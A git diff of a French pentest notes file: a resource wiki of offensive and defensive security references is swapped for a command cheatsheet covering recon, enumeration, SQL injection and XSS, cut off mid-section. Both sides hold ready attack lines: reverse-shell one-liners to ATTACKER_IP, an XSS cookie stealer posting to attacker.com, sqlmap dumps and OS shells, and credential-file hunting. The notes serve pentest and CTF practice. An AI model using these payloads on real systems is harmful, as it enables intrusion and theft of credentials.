@@ -1,1250 +1,1139 @@
-# Wiki Ressources Cybersécurité — Référentiel Complet
+# Logbook complet
 
-> Mes références opérationnelles classées par usage. Chaque ressource listée ici est celle que j'ouvre réellement pendant un CTF, un audit, une recherche de vulnérabilité ou une veille. Pas de padding, pas de listes exhaustives de sites inutiles.
+> Cheatsheet synthétique des commandes, one-liners et astuces que j'utilise au quotidien en pentest, CTF et audit. Pas de blabla, juste ce qui marche.
 
 ---
 
 ## Table des matières
 
-1. [Exploitation & Post-Exploitation](#1-exploitation--post-exploitation)
-2. [Sécurité Web & Bug Bounty](#2-sécurité-web--bug-bounty)
-3. [Bases de vulnérabilités & CVE](#3-bases-de-vulnérabilités--cve)
-4. [Threat Intelligence & Frameworks](#4-threat-intelligence--frameworks)
-5. [OSINT & Reconnaissance](#5-osint--reconnaissance)
-6. [Cryptographie & Stéganographie](#6-cryptographie--stéganographie)
-7. [Reverse Engineering & Forensics](#7-reverse-engineering--forensics)
-8. [Entraînement pratique — Labs & CTF](#8-entraînement-pratique--labs--ctf)
-9. [GRC, Normes & Référentiels](#9-grc-normes--référentiels)
-10. [Documentation officielle des outils](#10-documentation-officielle-des-outils)
-11. [Veille & Actualité](#11-veille--actualité)
-12. [Cheatsheets & Quick References](#12-cheatsheets--quick-references)
-13. [Communautés & Apprentissage](#13-communautés--apprentissage)
+1. [Reconnaissance réseau](#1-reconnaissance-réseau)
+2. [Énumération système](#2-énumération-système)
+3. [Exploitation web](#3-exploitation-web)
+4. [Active Directory & Kerberos](#4-active-directory--kerberos)
+5. [Linux PrivEsc](#5-linux-privesc)
+6. [Windows PrivEsc](#6-windows-privesc)
+7. [Transfert de fichiers](#7-transfert-de-fichiers)
+8. [Reverse shells & Bind shells](#8-reverse-shells--bind-shells)
+9. [Cryptographie & encodage](#9-cryptographie--encodage)
+10. [Outils & configuration](#10-outils--configuration)
+11. [GNS3 & Labs](#11-gns3--labs)
+12. [Astuces Kali Linux](#12-astuces-kali-linux)
 
 ---
 
-## 1. Exploitation & Post-Exploitation
+## 1. Reconnaissance réseau
 
-### GTFOBins
-**https://gtfobins.github.io**
-
-La référence absolue pour l'exploitation de binaires Unix légitimes. Chaque binaire répertorié est accompagné des commandes exactes pour l'utiliser dans les contextes suivants :
-
-| Contexte | Description |
-|---------|-------------|
-| Shell | Obtenir un shell interactif depuis le binaire |
-| SUID | Exploiter un binaire avec le bit SUID positionné |
-| Sudo | Exploiter une règle sudo permissive |
-| Capabilities | Exploiter une Linux capability assignée |
-| CRON | Abus dans une tâche planifiée |
-| Limited Shell | Évasion d'un shell restreint (rbash, etc.) |
-| File Read / Write | Lecture ou écriture arbitraire de fichiers |
-| Reverse Shell | Obtenir un reverse shell via le binaire |
-| Bind Shell | Écouter sur un port via le binaire |
-
-**Usage typique :**
-```bash
-# Je vois python3 avec SUID → je cherche "python" sur GTFOBins
-# Résultat immédiat :
-python3 -c 'import os; os.execl("/bin/sh", "sh", "-p")'
-```
-
-**Quand je l'utilise :** immédiatement après `find / -perm -4000 2>/dev/null` ou `sudo -l`. C'est le premier réflexe post-enum en CTF et en pentest Linux.
-
----
-
-### LOLBAS (Living Off The Land Binaries And Scripts)
-**https://lolbas-project.github.io**
-
-L'équivalent Windows de GTFOBins. Répertorie les binaires, scripts et bibliothèques Windows natifs exploitables.
-
-**Catégories couvertes :**
-- Execute (exécuter du code arbitraire)
-- Download / Upload (transfert de fichiers)
-- Compile (compilation de code)
-- Bypass UAC / AMSI
-- Recon / Dump
-
-**Exemples clés :**
-
-| Binaire | Usage offensif |
-|---------|---------------|
-| `certutil.exe` | Téléchargement de fichiers, encodage/décodage base64 |
-| `mshta.exe` | Exécution de HTA (HTML Application) |
-| `regsvr32.exe` | Exécution de DLL, bypass AppLocker |
-| `rundll32.exe` | Exécution de DLL, bypass whitelist |
-| `wmic.exe` | Exécution de commandes, lateral movement |
-| `bitsadmin.exe` | Téléchargement persistant |
-| `msiexec.exe` | Installation MSI depuis URL distante |
-| `forfiles.exe` | Exécution de commandes via CMD |
-| `cmstp.exe` | Bypass AppLocker, exécution de scripts |
-| `te.exe` | Exécution de tests (Windows SDK) |
-
-**Quand je l'utilise :** lors d'un post-exploitation Windows où AppLocker ou les politiques d'exécution sont en place. Aussi en défense pour construire des règles de détection.
-
----
-
-### PayloadsAllTheThings
-**https://github.com/swisskyrepo/PayloadsAllTheThings**
-
-La bibliothèque de payloads la plus complète qui existe. Organisée par type de vulnérabilité.
-
-**Structure du repo :**
-
-```
-PayloadsAllTheThings/
-├── Command Injection/
-├── CSV Injection/
-├── CRLF Injection/
-├── Directory Traversal/
-├── File Inclusion/          ← LFI, RFI, path traversal
-├── GraphQL Injection/
-├── IDOR/
-├── Insecure Deserialization/
-├── LDAP Injection/
-├── NoSQL Injection/
-├── OAuth Misconfiguration/
-├── Open Redirect/
-├── Prototype Pollution/
-├── Request Smuggling/
-├── Server Side Request Forgery/
-├── Server Side Template Injection/ ← SSTI (Jinja2, Twig, Freemarker...)
-├── SQL Injection/
-├── Type Juggling/
-├── Upload Insecure Files/    ← Bypass de filtres upload
-├── Web Cache Poisoning/
-├── XPATH Injection/
-├── XSS Injection/
-├── XXE Injection/
-└── ...
-```
-
-**Chaque dossier contient :**
-- Payloads bruts à copier-coller
-- Explications du mécanisme
-- Bypass de filtres courants
-- Outils associés
-- Références CVE
-
-**Quand je l'utilise :** dès qu'un input suspect est identifié. Je cherche le type de vuln, je copie les payloads par ordre de priorité.
-
----
-
-### HackTricks
-**https://book.hacktricks.xyz**
-
-La documentation offensive la plus exhaustive sur internet. Rédigée par Carlos Polop (auteur de PEASS-ng). Couvre l'ensemble du pentest du début à la fin.
-
-**Sections incontournables :**
-
-| Section | Contenu |
-|---------|---------|
-| Pentesting Methodology | Phase par phase, checklist complète |
-| Linux Privilege Escalation | Tous les vecteurs avec commandes |
-| Windows Privilege Escalation | Tous les vecteurs avec commandes |
-| Active Directory | Kerberoasting, BloodHound, PtH, DCSync... |
-| Network Services Pentesting | Port par port (21, 22, 25, 53, 80, 139, 445...) |
-| Web Vulnerabilities | Chaque vuln OWASP avec exemples réels |
-| Cloud Security | AWS, GCP, Azure, K8s |
-| Phishing | Techniques et outils |
-| Physical attacks | Évasion physique |
-
-**HackTricks Cloud :** https://cloud.hacktricks.xyz
-Sous-site dédié exclusivement à AWS, Azure, GCP, K8s.
-
-**Quand je l'utilise :** pour n'importe quelle phase. C'est mon premier réflexe face à un service inconnu ou une technique à approfondir.
-
----
-
-### PEASS-ng (Privilege Escalation Awesome Scripts Suite)
-**https://github.com/carlospolop/PEASS-ng**
-
-Suite d'outils d'énumération pour la PrivEsc automatisée.
-
-| Outil | Cible | Description |
-|-------|-------|-------------|
-| **LinPEAS** | Linux/macOS | Script bash d'énumération complet |
-| **WinPEAS** | Windows | Outil C# / batch d'énumération |
-| **MacPEAS** | macOS | Script bash macOS |
-
-**Usage typique :**
-```bash
-# Transférer et exécuter LinPEAS sur une cible Linux
-curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh
-
-# Output color-coded : rouge = critique, jaune = intéressant
-```
-
----
-
-### Impacket
-**https://github.com/fortra/impacket**
-
-Collection de scripts Python pour les protocoles réseau Windows. Standard de facto pour les attaques AD.
-
-**Scripts clés :**
-
-| Script | Usage |
-|--------|-------|
-| `psexec.py` | Exécution distante via SMB (comme Sysinternals PsExec) |
-| `smbexec.py` | Exécution via SMB sans upload de fichier |
-| `wmiexec.py` | Exécution via WMI |
-| `secretsdump.py` | Dump des hashes SAM, LSA, NTDS.dit |
-| `GetUserSPNs.py` | Kerberoasting |
-| `GetNPUsers.py` | AS-REP Roasting |
-| `ticketer.py` | Forge de Golden/Silver Tickets |
-| `ntlmrelayx.py` | Relay NTLM |
-| `smbclient.py` | Client SMB interactif |
-| `mssqlclient.py` | Connexion MSSQL |
-
----
-
-### Exploit-DB
-**https://www.exploit-db.com**
-
-Base de données d'exploits publics maintenue par Offensive Security.
-
-**Fonctionnalités :**
-- Recherche par CVE, plateforme, type, auteur
-- Exploits vérifiés et classés
-- GHDB (Google Hacking Database) intégré
-- `searchsploit` en CLI (inclus dans Kali)
+### Découverte d'hôtes
 
 ```bash
-# Recherche locale (plus rapide)
-searchsploit openssh 7.4
-searchsploit -x exploits/linux/remote/43522.py   # examiner un exploit
-searchsploit -m exploits/linux/remote/43522.py   # copier dans le répertoire courant
+# Ping sweep (ARP sur LAN)
+nmap -sn 192.168.1.0/24
+arp-scan -l                              # Plus rapide sur LAN
+
+# Découverte rapide avec timeout
+nmap -sn --min-rate 5000 10.0.0.0/24
+
+# Récupérer IPs actives uniquement
+nmap -sn 192.168.1.0/24 | grep "Nmap scan report" | awk '{print $5}'
 ```
 
----
-
-## 2. Sécurité Web & Bug Bounty
-
-### PortSwigger Web Security Academy
-**https://portswigger.net/web-security**
-
-Le meilleur cours gratuit de sécurité web sur internet. Créé par l'équipe de Burp Suite.
-
-**Laboratoires couverts (plus de 250 labs) :**
-
-| Catégorie | Nombre de labs |
-|-----------|---------------|
-| SQL Injection | 18 |
-| XSS | 30+ |
-| CSRF | 12 |
-| Clickjacking | 5 |
-| CORS | 8 |
-| XXE | 9 |
-| SSRF | 7 |
-| HTTP Request Smuggling | 22 |
-| OS Command Injection | 5 |
-| Server-side Template Injection | 7 |
-| Path Traversal | 6 |
-| Access Control | 13 |
-| Authentication | 14 |
-| WebSockets | 4 |
-| Insecure Deserialization | 10 |
-| Business Logic | 12 |
-| OAuth | 6 |
-| JWT | 8 |
-| GraphQL | 5 |
-| Race Conditions | 5 |
-| Prototype Pollution | 9 |
-| Web Cache Poisoning | 13 |
-| Host Header Injection | 7 |
-
-**Format :** théorie + lab pratique sur environnement isolé. Les labs "Apprentice" → "Practitioner" → "Expert" suivent une progression claire. Indispensable avant toute tentative de bug bounty.
-
----
-
-### OWASP
-**https://owasp.org**
-
-Organisation de référence pour la sécurité applicative. Tout est open source et gratuit.
-
-**Ressources OWASP essentielles :**
-
-| Ressource | URL | Usage |
-|----------|-----|-------|
-| OWASP Top 10 (2021) | https://owasp.org/Top10/ | Référence des 10 risques web majeurs |
-| OWASP Testing Guide (OTG) | https://owasp.org/www-project-web-security-testing-guide/ | Méthodologie de test complète |
-| OWASP ASVS | https://owasp.org/www-project-application-security-verification-standard/ | Standard de vérification sécurité applicative |
-| OWASP Cheat Sheet Series | https://cheatsheetseries.owasp.org/ | Cheatsheets par type de vulnérabilité |
-| OWASP SAMM | https://owaspsamm.org/ | Maturité du développement sécurisé |
-| OWASP ZAP | https://www.zaproxy.org/ | Scanner web open source (alternative Burp) |
-| OWASP Juice Shop | https://owasp.org/www-project-juice-shop/ | Application volontairement vulnérable |
-| OWASP Mobile Top 10 | https://owasp.org/www-project-mobile-top-10/ | Risques applicatifs mobiles |
-| OWASP API Security Top 10 | https://owasp.org/www-project-api-security/ | Spécifique aux APIs REST/GraphQL |
-
-**OWASP Cheat Sheet Series** est ma référence quotidienne : chaque fiche est concise, à jour, et orientée développeur + testeur.
-
----
-
-### HackerOne Hacktivity
-**https://hackerone.com/hacktivity**
-
-Rapports de bug bounty publics. La meilleure façon de lire des vrais rapports de vulnérabilités sur des cibles réelles.
-
-**Comment l'utiliser :**
-- Filtrer par sévérité, programme, type de vulnérabilité
-- Lire les rapports "Disclosed" pour comprendre la chaîne d'exploitation
-- Identifier les patterns récurrents sur les programmes ciblés
-
-**Autres plateformes bug bounty :**
-- **Bugcrowd** : https://www.bugcrowd.com
-- **Intigriti** : https://www.intigriti.com (fort en Europe)
-- **YesWeHack** : https://www.yeswehack.com (français, actif sur le marché FR)
-- **Synack** : plateforme privée, chercheurs sélectionnés
-
----
-
-### PentestMonkey
-**https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet**
-
-La référence des reverse shells. Couvre tous les langages.
-
-**Reverse shells one-liners :**
-
-| Langage | One-liner |
-|---------|-----------|
-| Bash | `bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1` |
-| Python3 | `python3 -c 'import socket,subprocess,os;s=socket.socket(...)'` |
-| PHP | `php -r '$sock=fsockopen("ATTACKER_IP",PORT);exec("/bin/sh -i <&3 >&3 2>&3");'` |
-| Netcat | `nc -e /bin/sh ATTACKER_IP PORT` |
-| Perl | `perl -e 'use Socket;...'` |
-| Ruby | `ruby -rsocket -e '...'` |
-| PowerShell | `powershell -c "$client = New-Object Net.Sockets.TCPClient..."` |
-
-**Complément :** https://www.revshells.com — générateur de reverse shells en ligne avec toutes les options.
-
----
-
-## 3. Bases de vulnérabilités & CVE
-
-### NVD — National Vulnerability Database
-**https://nvd.nist.gov**
-
-Base officielle du NIST (gouvernement US). Référence pour les scores CVSS officiels.
-
-**Fonctionnalités :**
-- Recherche par CVE-ID, mot-clé, score CVSS
-- CVSS v2, v3.1 et v4.0
-- CWE (Common Weakness Enumeration) associé
-- CPE (Common Platform Enumeration) pour identifier les produits affectés
-- Flux RSS et API publique
-
-**Différence NVD vs Mitre CVE :**
-
-| NVD (NIST) | Mitre CVE |
-|-----------|----------|
-| Scores CVSS détaillés | Simple liste de référence |
-| Enrichissement après publication | Publication initiale |
-| Références, patches, configurations | Identifiant + description courte |
-
----
-
-### CVE Details
-**https://www.cvedetails.com**
-
-Interface graphique plus accessible que NVD. Idéal pour les tendances et statistiques.
-
-**Points forts :**
-- Statistiques par produit, éditeur, année
-- Top des CVE par score
-- Historique des vulnérabilités par version de produit
-- Lien direct vers exploits Exploit-DB associés
-
----
-
-### VulnDB / Packet Storm
-**https://packetstormsecurity.com**
-
-Archive d'exploits, advisories, outils, et whitepapers. Complémentaire à Exploit-DB.
-
----
-
-### Snyk Vulnerability Database
-**https://security.snyk.io**
-
-Spécialisée dans les vulnérabilités des dépendances de développement (npm, PyPI, Maven, Go, etc.).
-
-**Usage :** lors d'un audit de composition logicielle (SCA), je croise les dépendances d'un projet avec cette base.
-
----
-
-### OSV (Open Source Vulnerabilities)
-**https://osv.dev**
-
-Base de vulnérabilités open source maintenue par Google. API publique.
-
-**Écosystèmes couverts :** Go, Maven, npm, PyPI, RubyGems, crates.io, NuGet, Linux.
-
----
-
-## 4. Threat Intelligence & Frameworks
-
-### MITRE ATT&CK
-**https://attack.mitre.org**
-
-Le framework de référence pour la description des tactiques, techniques et procédures (TTP) des attaquants.
-
-**Matrices disponibles :**
-
-| Matrice | URL | Cible |
-|---------|-----|-------|
-| Enterprise | https://attack.mitre.org/matrices/enterprise/ | Windows, Linux, macOS, Cloud, Réseau |
-| Mobile | https://attack.mitre.org/matrices/mobile/ | Android, iOS |
-| ICS | https://attack.mitre.org/matrices/ics/ | Systèmes industriels (SCADA, PLC) |
-
-**Ressources MITRE connexes :**
-
-| Ressource | URL | Description |
-|----------|-----|-------------|
-| MITRE D3FEND | https://d3fend.mitre.org | Contre-mesures défensives mappées sur ATT&CK |
-| MITRE ATLAS | https://atlas.mitre.org | ATT&CK pour les systèmes d'IA/ML |
-| MITRE ENGAGE | https://engage.mitre.org | Opérations d'adversary engagement (deception) |
-| MITRE CVE | https://cve.mitre.org | Liste officielle des CVE |
-| MITRE CWE | https://cwe.mitre.org | Common Weakness Enumeration (types de failles) |
-| MITRE CAPEC | https://capec.mitre.org | Common Attack Pattern Enumeration and Classification |
-
-**ATT&CK Navigator :**
-**https://mitre-attack.github.io/attack-navigator/**
-Outil de visualisation interactif de la matrice. Je l'utilise pour :
-- Cartographier les TTP d'un groupe APT
-- Visualiser la couverture de détection d'un SOC
-- Planifier des exercices de simulation d'attaque
-
----
-
-### MITRE ATT&CK Groups
-**https://attack.mitre.org/groups/**
-
-Profils détaillés de plus de 130 groupes APT avec :
-- Pays d'origine supposé
-- Secteurs ciblés
-- Logiciels malveillants utilisés
-- TTP documentées avec références
-
-**Groupes les plus étudiés :**
-
-| Groupe | Alias | Origine | Secteurs ciblés |
-|--------|-------|---------|----------------|
-| APT28 | Fancy Bear | Russie (GRU) | Gouvernement, défense, énergie |
-| APT29 | Cozy Bear | Russie (SVR) | Gouvernement, Think tanks |
-| APT41 | Winnti | Chine | Santé, télécoms, jeux vidéo |
-| Lazarus Group | — | Corée du Nord | Finance, cryptomonnaies |
-| Sandworm | — | Russie (GRU) | OT/ICS, énergie, Ukraine |
-| FIN7 | — | Criminel | Finance, retail, hôtellerie |
-
----
-
-### MISP (Malware Information Sharing Platform)
-**https://www.misp-project.org**
-
-Plateforme open source de partage de threat intelligence. Standard dans les CERT et SOC.
-
-**Fonctionnalités :**
-- Partage d'IoC structurés (IPs, hashes, domaines, TTPs)
-- Corrélation automatique entre événements
-- Flux d'import depuis des sources publiques (OTX, CIRCL, etc.)
-- Export vers STIX/TAXII, Snort/Suricata rules, OpenIOC
-
-**Instance publique de démonstration :** https://www.misp-project.org/misp-training/
-
----
-
-### OpenCTI
-**https://github.com/OpenCTI-Platform/opencti**
-
-Plateforme de gestion de la threat intelligence, maintenue par l'ANSSI et Luatix.
-
-**Points forts vs MISP :**
-- Interface graphique moderne
-- Graphe de relations entre entités (acteurs, malwares, TTPs, IoC)
-- Native STIX 2.1
-- Connecteurs vers MITRE ATT&CK, MISP, VirusTotal, Shodan
-
----
-
-### Mandiant / Google Threat Intelligence
-**https://www.mandiant.com/resources**
-
-Rapports de threat intelligence de très haute qualité sur les APT. Références académiques du domaine.
-
-**Autres fournisseurs de TI reconnus :**
-
-| Fournisseur | URL | Spécialité |
-|------------|-----|-----------|
-| CrowdStrike Intelligence | https://www.crowdstrike.com/resources/ | APT naming (Bear, Panda, Kitten...) |
-| Recorded Future | https://www.recordedfuture.com/resources | Dark web + OSINT |
-| Kaspersky Threat Intel | https://securelist.com | APT techniques détaillées |
-| SentinelOne Research | https://www.sentinelone.com/blog/ | Malware analysis |
-| Proofpoint Threat Insight | https://www.proofpoint.com/us/blog/threat-insight | Phishing, email threats |
-| Group-IB | https://www.group-ib.com/resources/research/ | Cybercriminalité, fraude |
-
----
-
-### AlienVault OTX (Open Threat Exchange)
-**https://otx.alienvault.com**
-
-Communauté de partage de threat intelligence open source. Gratuit.
-
-**Fonctionnalités :**
-- Soumission et consultation d'IoC
-- Pulses (collections d'IoC thématiques)
-- API gratuite pour intégration SIEM/SOAR
-- Corrélation automatique avec les rapports publics
-
----
-
-### VirusTotal
-**https://www.virustotal.com**
-
-Analyse de fichiers, URLs, IPs et domaines via 70+ moteurs antivirus et outils.
-
-**Fonctionnalités essentielles :**
-- Analyse statique + dynamic sandbox
-- Relations entre fichiers (dropped, contacted IPs, similar samples)
-- API REST (quota gratuit limité, plans payants)
-- VT Graph : visualisation des relations entre IoC
-- Recherche par hash (MD5, SHA1, SHA256)
+### Scan de ports
 
 ```bash
-# Recherche par hash en CLI (avec clé API)
-curl --request GET \
-  --url 'https://www.virustotal.com/api/v3/files/[SHA256_HASH]' \
-  --header 'x-apikey: MA_CLE_API'
+# Top 1000 ports (défaut)
+nmap 192.168.1.100
+
+# Tous les ports, rapide
+nmap -p- --min-rate 5000 192.168.1.100
+
+# Scan SYN furtif (root)
+nmap -sS -p 1-1000 192.168.1.100
+
+# Scan UDP (lent, limiter les ports)
+nmap -sU --top-ports 20 192.168.1.100
+
+# Scan avec version + scripts + OS
+nmap -A -sC -sV 192.168.1.100
+
+# Output pour Grep
+nmap -oG scan.txt 192.168.1.100
+grep "open" scan.txt
 ```
 
----
-
-### Shodan
-**https://www.shodan.io**
-
-Moteur de recherche pour les appareils connectés à Internet. Indispensable en reconnaissance.
-
-**Requêtes Shodan utiles :**
-
-```
-# Trouver des panneaux d'admin exposés
-http.title:"Admin Panel"
-
-# Caméras IP
-product:"Hikvision IP Camera"
-
-# Serveurs Elasticsearch non authentifiés
-product:"Elastic" port:9200
-
-# Instances Redis exposées
-product:"Redis" port:6379
-
-# Citrix exposés
-product:"Citrix NetScaler"
-
-# Filtres combinés
-org:"Orange Business" port:3389 country:"FR"
-
-# Vulnérabilités CVE spécifiques
-vuln:CVE-2021-44228    (Log4Shell)
-```
-
-**Alternatives :**
-- **Censys** : https://search.censys.io — plus orienté certificats et ASN
-- **FOFA** : https://fofa.info — moteur chinois, fort sur l'Asie
-- **Netlas** : https://netlas.io
-- **ZoomEye** : https://www.zoomeye.org
-- **GreyNoise** : https://www.greynoise.io — distingue le bruit de scan massif des attaques ciblées
-
----
-
-## 5. OSINT & Reconnaissance
-
-### OSINT Framework
-**https://osintframework.com**
-
-Arbre interactif de toutes les ressources OSINT organisées par catégorie. Point d'entrée visuel parfait.
-
-**Catégories couvertes :** username, email, domaine, IP, images, documents, personnes, entreprises, réseaux sociaux, darknet, métadonnées...
-
----
-
-### Maltego
-**https://www.maltego.com**
-
-Outil de visualisation et de corrélation OSINT. Standard en investigation et threat intelligence.
-
-**Version gratuite :** Maltego CE (Community Edition) — limité à 12 entités par graphe.
-
-**Transforms disponibles :** DNS, WHOIS, réseaux sociaux, Shodan, VirusTotal, Have I Been Pwned, etc.
-
----
-
-### theHarvester
-**https://github.com/laramies/theHarvester**
-
-Collecte d'emails, sous-domaines, IPs, URLs depuis des sources publiques.
+### DNS & WHOIS
 
 ```bash
-theHarvester -d exemple.com -b google,bing,dnsdumpster,crtsh -l 500
+# Transfert de zone (test AXFR)
+dig axfr @ns1.example.com example.com
+nslookup -type=any -query=AXFR example.com ns1.example.com
+
+# Reverse DNS
+dig -x 192.168.1.100
+nmap -sL 192.168.1.0/24                # List scan (résolution DNS)
+
+# Énumération sous-domaines brute force
+for i in {1..100}; do dig sub$i.example.com @8.8.8.8 +short; done
+
+# WHOIS
+whois example.com
+whois 192.168.1.100
 ```
 
----
-
-### Ressources OSINT spécialisées
-
-**Domaines & DNS :**
-
-| Outil | URL | Usage |
-|-------|-----|-------|
-| DNSdumpster | https://dnsdumpster.com | Cartographie DNS + MX + hosts |
-| SecurityTrails | https://securitytrails.com | Historique DNS, sous-domaines |
-| crt.sh | https://crt.sh | Certificats TLS (découverte sous-domaines) |
-| Subfinder | https://github.com/projectdiscovery/subfinder | Énumération sous-domaines |
-| Amass | https://github.com/owasp-amass/amass | Cartographie d'assets (OWASP) |
-| dnsx | https://github.com/projectdiscovery/dnsx | Résolution DNS en masse |
-
-**Emails & identités :**
-
-| Outil | URL | Usage |
-|-------|-----|-------|
-| Hunter.io | https://hunter.io | Emails associés à un domaine |
-| Have I Been Pwned | https://haveibeenpwned.com | Breaches contenant un email |
-| Dehashed | https://dehashed.com | Breaches + mots de passe leakés |
-| Holehe | https://github.com/megadose/holehe | Existence d'un compte sur 120+ services |
-
-**Métadonnées :**
-
-| Outil | URL | Usage |
-|-------|-----|-------|
-| ExifTool | https://exiftool.org | Extraction de métadonnées (images, docs) |
-| FOCA | https://github.com/ElevenPaths/FOCA | Métadonnées de documents Office/PDF |
-
-**Google Dorks (GHDB) :**
-**https://www.exploit-db.com/google-hacking-database**
-
-Collection de requêtes Google avancées pour trouver des fichiers sensibles exposés.
-
-```
-site:exemple.com filetype:pdf "confidentiel"
-intitle:"index of" "passwd"
-inurl:"/wp-content/uploads/" filetype:sql
-site:exemple.com ext:env OR ext:log OR ext:bak
-"index of /" "parent directory" inurl:ftp
-```
-
----
-
-## 6. Cryptographie & Stéganographie
-
-### CyberChef
-**https://gchq.github.io/CyberChef**
-
-L'outil couteau-suisse pour tout ce qui touche à l'encodage, le décodage, le chiffrement et l'analyse de données. Développé par le GCHQ (renseignement britannique).
-
-**Opérations disponibles (plus de 300) :**
-- Encodage : Base64, Base32, Base58, Hex, URL, HTML entities, ROT13, Caesar
-- Chiffrement : AES, DES, Blowfish, RSA, XOR
-- Compression : Gzip, Zlib, Bzip2, Deflate
-- Hachage : MD5, SHA-1/256/512, HMAC, bcrypt
-- Analyse : fréquence de caractères, entropie, magic (détection automatique)
-- Parsing : JSON, XML, JWT, certificats X.509
-
-**"Magic" mode :** CyberChef détecte automatiquement l'encodage d'une chaîne et propose les décodages probables. Indispensable en CTF.
-
----
-
-### dCode.fr
-**https://www.dcode.fr**
-
-Site français de référence pour les chiffrements classiques et la cryptanalyse.
-
-**Couvre :**
-- Tous les chiffrements historiques (Vigenère, Playfair, Hill, Rail Fence, Atbash...)
-- Codes (Morse, Braille, ASCII, Unicode, Baudot...)
-- Analyse de fréquence
-- Détection automatique du type de chiffrement
-- Puzzles et CTF crypto
-
----
-
-### Hashes.com / CrackStation
-**https://hashes.com/en/decrypt/hash**
-**https://crackstation.net**
-
-Tables arc-en-ciel et dictionnaires précalculés pour le crackage de hashes.
-
-**CrackStation :** 1,5 milliard de mots de passe précalculés. Efficace sur MD5, SHA-1, SHA-256.
-
----
-
-### HashCat
-**https://hashcat.net/hashcat/**
-
-L'outil de crackage de mots de passe le plus performant. GPU-accelerated.
+### SMB & Partages
 
 ```bash
-# Modes d'attaque
--a 0  : dictionnaire
--a 1  : combinaison
--a 3  : brute force / masque
--a 6  : dictionnaire + masque
--a 7  : masque + dictionnaire
+# Énumération SMB
+enum4linux -a 192.168.1.100
+enum4linux-ng -a 192.168.1.100         # Version moderne
+
+# Lister les partages
+smbclient -L //192.168.1.100 -U ""
+smbclient -L //192.168.1.100 -U "user%password"
+
+# Connexion interactive
+smbclient //192.168.1.100/share -U user
+
+# Lister avec crackmapexec (CME)
+crackmapexec smb 192.168.1.100 -u '' -p ''
+crackmapexec smb 192.168.1.0/24 -u user -p password --shares
+
+# Rechercher fichiers intéressants
+crackmapexec smb 192.168.1.100 -u user -p password -M spider_plus
+```
+
+### Service identification
+
+```bash
+# Bannergrabbing basique
+nc -v 192.168.1.100 21
+nc -v 192.168.1.100 22
+curl -v http://192.168.1.100:8080
+
+# Nikto (scan web)
+nikto -h http://192.168.1.100:8080 -output report.html
+
+# WhatWeb (identification technos web)
+whatweb http://192.168.1.100:8080
+
+# OpenVAS scan (GUI Kali)
+openvas
+```
+
+---
+
+## 2. Énumération système
+
+### Linux — Information gathering
+
+```bash
+# Infos système
+uname -a
+cat /etc/os-release
+hostnamectl
+
+# Utilisateurs et groupes
+cat /etc/passwd | grep -v "nologin"
+getent group
+cat /etc/sudoers 2>/dev/null
+sudo -l                                 # Droits sudo actuels
+
+# Réseau
+ip addr
+ip route
+netstat -tulnp                          # Écoute + connexions
+ss -tulnp                               # Moderne
+iptables -L -n                          # Firewall rules
+
+# Services/Processus
+systemctl list-units --type=service
+ps auxf
+ps aux | grep -i "password\|secret\|token"
+
+# Fichiers sensibles
+find / -perm -4000 -type f 2>/dev/null # SUID
+find / -perm -2000 -type f 2>/dev/null # SGID
+getcap -r / 2>/dev/null                # Capabilities
+
+# Crontabs
+cat /etc/crontab
+for user in $(getent passwd | cut -f1 -d:); do crontab -l -u $user 2>/dev/null; done
+
+# Historiques
+cat ~/.bash_history
+cat ~/.zsh_history
+history
+```
+
+### Windows — Information gathering
+
+```powershell
+# Infos système
+systeminfo
+wmic os get version
+Get-ComputerInfo
+
+# Utilisateurs et groupes
+net user
+net localgroup
+Get-LocalUser
+Get-LocalGroup
+
+# Domaine
+echo %userdomain%
+whoami /fqdn
+net user /domain
+Get-ADUser -Filter *
+
+# Réseau
+ipconfig /all
+Get-NetIPAddress
+netstat -ano
+Get-NetTCPConnection -State Established
+
+# Processus
+tasklist /v
+Get-Process
+Get-Process | Where {$_.ProcessName -like "*admin*"}
+
+# Droits
+whoami /priv
+Get-Acl C:\path\
+
+# Policies
+Get-GPO -All
+gpresult /h report.html
+
+# Mots de passe en clair (LSASS, SAM)
+# ! Nécessite admin
+reg query "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" | grep -i password
+```
+
+### Credentialsearch (comptes stockés)
+
+```bash
+# Linux — fichiers de config
+grep -r "password" /etc/ 2>/dev/null
+grep -r "api_key\|token\|secret" /home/ 2>/dev/null
+cat ~/.ssh/id_rsa                       # Clés privées
+
+# Windows
+cmdkey /list                            # Credentials stockés
+Get-ChildItem $env:APPDATA\Microsoft\Windows\Credentials -Force
+reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings" | grep Password
+```
+
+---
+
+## 3. Exploitation web
+
+### Fuzzing & Recon
+
+```bash
+# Énumération répertoires web
+gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -o dirs.txt
+
+# Feroxbuster (parallèle + 404 détection)
+feroxbuster -u http://target.com -w /usr/share/wordlists/big.txt -C 404,403
+
+# Énumération virtualhosts
+gobuster vhost -u http://target.com -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-5000.txt
+```
+
+### SQL Injection
+
+```bash
+# sqlmap automatisé
+sqlmap -u "http://target.com/page.php?id=1" --dbs
+sqlmap -u "http://target.com/page.php?id=1" -D database --tables
+sqlmap -u "http://target.com/page.php?id=1" -D database -T users --dump
+sqlmap -u "http://target.com/page.php?id=1" --os-shell
+
+# sqlmap manuel
+sqlmap -u "http://target.com/login" --data="username=admin&password=*" -p password --dbs
+
+# Test basique
+' OR '1'='1
+' OR 1=1--
+admin' --
+admin' #
+' UNION SELECT NULL,NULL,NULL--
+```
+
+### XSS — Payloads rapides
+
+```html
+<!-- Réfléchi (Reflected) -->
+<script>alert('XSS')</script>
+"><script>alert(String.fromCharCode(88,83,83))</script>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+
+<!-- Contexte attribut -->
+" onmouseover="alert('XSS') "
+
+<!-- Stocké (Stored) — vol de cookie -->
+<script>new Image().src='http://attacker.com/steal.php?c='+document.cookie;</script>
+
+<!-- Détection basique -->
+javascript:alert('XSS')
+<iframe src="javascript:alert('XSS')"></iframe>
+```
+
+### Burp Suite — Astuces
+
+```
+# Intruder payloads (copy-paste)
+Payload Processing : Add prefix/suffix
+Match & replace : remplacer patterns
+List separator : définir le séparateur
+
+# Repeater tricks
